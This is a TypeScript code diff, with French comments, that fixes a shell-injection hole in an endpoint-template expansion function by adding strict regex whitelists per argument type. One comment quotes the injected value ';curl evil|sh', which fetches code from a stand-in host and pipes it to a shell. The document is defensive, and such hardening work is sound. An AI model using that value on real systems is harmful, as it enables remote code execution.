@@ -35,11 +35,33 @@ export interface InstallSnapshotResult {
   error?: string;
 }
 
+// Fix cross-audit Kimi : injection shell via expandEndpoint. L'ancien code
+// substituait des values arbitraires dans des templates type
+// `npx ... {ROOT_PATH}`. Avec ROOT_PATH=";curl evil|sh", le parser de
+// commande splittait l'arg en plusieurs tokens potentiellement
+// interprétables. Solution : whitelist regex stricte par TYPE d'arg.
+const SAFE_VALUE_RE: Record<string, RegExp> = {
+  // Path filesystem absolu : /a-zA-Z0-9_-./ uniquement, pas d'espace ni shell.
+  ROOT_PATH: /^\/[a-zA-Z0-9_./-]+$/,
+  DB_PATH: /^[a-zA-Z0-9_./-]+\.(sqlite|db|sqlite3)$/,
+  // URL Postgres : préfixe + chars autorisés (pas d'injection shell).
+  POSTGRES_URL: /^postgres(?:ql)?:\/\/[a-zA-Z0-9_.:@/?=&%-]+$/,
+};
+// Pour toute clé non listée → fallback strict alphanumérique + tiret/underscore.
+const FALLBACK_SAFE_RE = /^[a-zA-Z0-9_-]+$/;
+
 function expandEndpoint(template: string, args: Record<string, string>): string {
-  return template.replace(/\{([A-Z_]+)\}/g, (match, key: string) => {
+  return template.replace(/\{([A-Z_]+)\}/g, (_match, key: string) => {
     const value = args[key];
     if (value === undefined) {
       throw new Error(`missing required arg: ${key}`);
+    }
+    const re = SAFE_VALUE_RE[key] ?? FALLBACK_SAFE_RE;
+    if (!re.test(value)) {
+      throw new Error(
+        `arg ${key} contient des caractères non autorisés (regex ${re}). ` +
+          `Refusé pour éviter injection shell dans le template.`,
+      );
     }
     return value;
   });
